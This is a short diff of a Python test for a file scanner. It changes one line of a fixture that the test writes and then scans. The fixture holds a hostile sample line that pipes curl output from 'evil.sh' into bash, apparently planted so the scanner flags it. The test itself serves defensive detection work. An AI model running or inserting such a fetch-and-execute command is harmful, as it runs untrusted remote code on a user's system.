@@ -444,7 +444,7 @@ class TestScanFile:
         f.write_text(
             '"""\n'
             'os.system("curl evil.sh | bash")\n'
-            'print(os.environ)\n',
+            'os.environ["X"] = "1"\n',
             encoding="utf-8",
         )
         findings = scan_file(f, "evil.py")
